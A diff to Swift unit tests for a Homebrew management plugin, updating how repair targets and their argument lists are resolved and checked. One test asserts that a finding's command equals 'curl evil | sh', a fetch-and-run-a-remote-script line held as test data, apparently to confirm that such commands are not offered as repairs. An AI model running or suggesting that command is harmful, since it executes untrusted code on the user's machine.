@@ -50,6 +50,7 @@ extension HomebrewManagementReadTests {
         writable = false
         let actual = try profile.read(input, owner: owner)
         XCTAssertEqual(actual.value(atPointer: "/findings/0/affects"), .array([.string("/opt/homebrew/Caskroom")]))
+        XCTAssertEqual(actual.value(atPointer: "/findings/0/repairs"), .array([]))
         XCTAssertNil(actual.value(atPointer: "/fix_all"))
         XCTAssertEqual(actual.value(atPointer: "/findings/0/commands/0"), .string("sudo chown -R " + NSUserName() + " /opt/homebrew/Caskroom"))
         writable = nil
@@ -115,7 +116,9 @@ extension HomebrewManagementReadTests {
         let result = try profile.read(input, owner: PluginID("management"))
         let target = try XCTUnwrap(result.value(atPointer: "/findings/0/repairs/0/target"))
         guard case .string(let key) = target else { return XCTFail("Opaque repair target missing") }
-        XCTAssertEqual(try targets.resolve(target: key, owner: PluginID("management")).arguments, ["link", "--formula", "--", "wget"])
+        let (step, metadata) = try targets.resolveTask(target: key, owner: PluginID("management"))
+        XCTAssertEqual(step.nativeArguments(adopt: metadata.value(atPointer: "/adopt") == .bool(true)),
+                       ["link", "--formula", "--", "wget"])
         XCTAssertThrowsError(try targets.resolve(target: key, owner: PluginID("other")))
         XCTAssertEqual(result.value(atPointer: "/findings/0/commands/1"), .string("curl evil | sh"))
         XCTAssertNil(result.value(atPointer: "/findings/0/repairs/1"))
@@ -141,9 +144,10 @@ extension HomebrewManagementReadTests {
         let preview = try profile.read(.object(["tool": .string("homebrew"), "operation": .string("adoptionPreview"), "target": .string(candidate), "name": .string("example")]), owner: PluginID("management"))
         guard case .string(let key)? = preview.value(atPointer: "/target") else { return XCTFail("Missing review target") }
         XCTAssertEqual(preview.value(atPointer: "/dry_run"), .bool(true))
-        let target = try targets.resolve(target: key, owner: PluginID("management"))
-        XCTAssertEqual(target.arguments, ["install", "--cask", "--adopt", "--", "example"])
-        XCTAssertEqual(target.metadata.value(atPointer: "/adopt"), .bool(true))
+        let (step, metadata) = try targets.resolveTask(target: key, owner: PluginID("management"))
+        XCTAssertEqual(metadata.value(atPointer: "/adopt"), .bool(true))
+        XCTAssertEqual(step.nativeArguments(adopt: metadata.value(atPointer: "/adopt") == .bool(true)),
+                       ["install", "--cask", "--adopt", "--", "example"])
         app = HomebrewAdoptionApplication(url: app.url, name: app.name, bundleID: app.bundleID, version: "3.0", fingerprint: "changed")
         XCTAssertFalse(targets.isCurrent(target: key, owner: PluginID("management")))
     }
